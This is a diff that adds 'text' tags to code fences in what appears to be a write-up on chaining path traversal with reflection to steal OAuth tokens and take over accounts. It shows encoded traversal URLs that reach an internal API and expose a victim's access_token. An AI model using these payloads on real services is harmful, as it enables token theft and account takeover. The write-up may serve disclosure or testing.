@@ -23,7 +23,7 @@ Traversal + reflection = OAuth token theft for arbitrary users → ATO.
 
 ### Step 1 — Map Internal Routing
 
-```
+```text
 External URL: https://target.example.com/api/resource/view/<SEGMENT>
 Internal:     http://127.0.0.1:<PORT>/v1/resource/<SEGMENT>?param1=value&param2=value&user_id=<YOUR_USER_ID>
 ```
@@ -32,7 +32,7 @@ Internal:     http://127.0.0.1:<PORT>/v1/resource/<SEGMENT>?param1=value&param2=
 
 ### Step 2 — Confirm Path Traversal
 
-```
+```text
 https://target.example.com/api/resource/view/ANYID%2F..%2FANYID
 ```
 
@@ -56,13 +56,13 @@ Probe internal API for endpoint returning full request object:
 
 Target internal URL (leaks victim's access_token):
 
-```
+```text
 http://127.0.0.1:<PORT>/v1/partners/<VICTIM_UUID>/statements/current?param1=value&user_id=<VICTIM_UUID>
 ```
 
 External URL with traversal (fully encoded):
 
-```
+```text
 https://target.example.com/api/resource/view/ANYID%2F..%2F..%2F..%2Fv1%2Fpartners%2F<VICTIM_UUID>%2Fstatements%2Fcurrent%3Fparam1%3Dvalue%26user_id%3D<VICTIM_UUID>%23
 ```
 
@@ -73,7 +73,7 @@ parse, decoded server-side before internal URL assembly.
 
 Resulting normalized internal request:
 
-```
+```text
 http://127.0.0.1:<PORT>/v1/partners/<VICTIM_UUID>/statements/current?param1=value&user_id=<VICTIM_UUID>
 ```
 
